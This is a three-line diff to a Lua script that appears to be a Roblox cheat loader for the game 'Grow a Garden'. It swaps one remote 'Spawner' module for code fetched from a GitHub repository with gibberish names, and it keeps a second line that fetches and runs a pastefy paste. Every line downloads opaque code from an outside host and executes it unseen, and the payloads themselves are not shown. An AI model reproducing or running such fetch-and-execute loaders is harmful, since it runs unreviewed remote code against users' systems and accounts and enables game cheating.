@@ -1,4 +1,3 @@
 wait("0.2")
-local Spawner = loadstring(game:HttpGet("https://codeberg.org/GrowAFilipino/GrowAGarden/raw/branch/main/Spawner.lua"))()
-Spawner.Load()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Darkscriptv2/ASDASDASD/refs/heads/main/SDGSFDGDFG"))()
 loadstring(game:HttpGet("https://pastefy.app/O1yBSZ1G/raw"))()
